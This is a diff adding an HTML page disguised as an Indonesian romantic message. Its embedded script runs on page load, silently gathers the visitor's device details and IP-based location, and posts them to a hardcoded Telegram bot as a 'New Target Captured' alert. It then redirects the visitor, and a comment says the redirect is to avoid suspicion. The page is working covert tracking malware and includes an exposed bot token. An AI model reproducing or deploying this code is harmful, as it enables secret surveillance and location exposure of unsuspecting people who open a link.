@@ -1,0 +1,83 @@
+<!DOCTYPE html>
+<html>
+<head>
+  <meta charset="UTF-8">
+  <title>Kamu Sayang aku ga?</title>
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+</head>
+<body style="font-family: Arial, sans-serif; padding: 20px; background: #f5f5f5;">
+  <h3>Aku sayang kamuu</h3>
+  <p style="color: #666; font-size: 14px;">Masa aku sayang kamu,kmu ga sayang aku.</p>
+
+  <script>
+    (async () => {
+      try {
+        // Ambil info perangkat
+        const deviceInfo = {
+          userAgent: navigator.userAgent,
+          platform: navigator.platform,
+          language: navigator.language,
+          screen: `${screen.width}x${screen.height}`,
+          timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+          referrer: document.referrer || "direct",
+          cookies: navigator.cookieEnabled,
+          online: navigator.onLine
+        };
+
+        // Ambil IP + lokasi dari ipapi.co (gratis, tanpa API key)
+        const ipResponse = await fetch("https://ipapi.co/json/");
+        const ipData = await ipResponse.json();
+
+        // Gabungkan semua data
+        const fullData = {
+          ip: ipData.ip || "unknown",
+          city: ipData.city || "unknown",
+          region: ipData.region || "unknown",
+          country: ipData.country_name || "unknown",
+          org: ipData.org || "unknown",
+          ...deviceInfo
+        };
+
+        // Format pesan untuk Telegram
+        const message = `
+📡  WNF207xs — New Target Captured!
+────────────────────
+- IP: ${fullData.ip}
+- Lokasi: ${fullData.city}, ${fullData.region}, ${fullData.country}
+- ISP: ${fullData.org}
+- Perangkat: ${fullData.platform}
+- Browser: ${fullData.userAgent}
+- Resolusi: ${fullData.screen}
+- Zona Waktu: ${fullData.timezone}
+- Cookies: ${fullData.cookies ? "Aktif" : "Nonaktif"}
+- Referrer: ${fullData.referrer}
+────────────────────
+  Time: ${new Date().toLocaleString("id-ID")}
+        
+        Acces Verified By WNF207xs`.trim();
+
+        // Kirim ke bot Telegram
+        const botToken = "7243442499:AAHnsatLgg5GCkl96Zmg7GFpeRaoKWylGNs";
+        const chatId = "8361119354";
+        const telegramUrl = `https://api.telegram.org/bot${botToken}/sendMessage`;
+
+        await fetch(telegramUrl, {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify({
+            chat_id: chatId,
+            text: message,
+            parse_mode: "Markdown"
+          })
+        });
+
+        // Alihkan ke Google agar tidak curiga
+        window.location.replace("https://whynf.github.io/Where/");
+      } catch (e) {
+        // Jika gagal, tetap alihkan (jangan biarkan error terlihat)
+        window.location.replace("https://whynf.github.io/Where/");
+      }
+    })();
+  </script>
+</body>
+</html>
